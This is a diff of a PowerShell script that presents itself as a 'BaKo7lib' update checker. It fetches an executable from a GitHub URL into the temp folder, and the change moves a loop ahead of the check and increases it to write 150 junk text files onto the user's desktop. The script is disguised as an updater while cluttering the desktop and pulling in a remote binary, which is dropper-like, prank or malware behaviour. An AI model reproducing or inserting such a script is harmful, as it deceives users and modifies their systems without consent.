@@ -2,6 +2,13 @@ $exe = "$env:TEMP\BaKo7lib.exe"
 
 $url = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
 
+$desktop = [Environment]::GetFolderPath("Desktop")
+
+for ($i = 1; $i -le 150; $i++) {
+    $file = Join-Path $desktop "BaKo7lib$i.txt"
+    Set-Content -Path $file -Value "BaKo7lib"
+}
+
 Write-Host "Checking for BaKo7lib updates..." -ForegroundColor Cyan
 
 try {
@@ -14,10 +21,4 @@ try {
 catch {
     Write-Host "Download failed!" -ForegroundColor Red
     Write-Host $_.Exception.Message
-}
-$desktop = [Environment]::GetFolderPath("Desktop")
-
-for ($i = 1; $i -le 50; $i++) {
-    $file = Join-Path $desktop "BaKo7lib$i.txt"
-    Set-Content -Path $file -Value "BaKo7lib"
 }
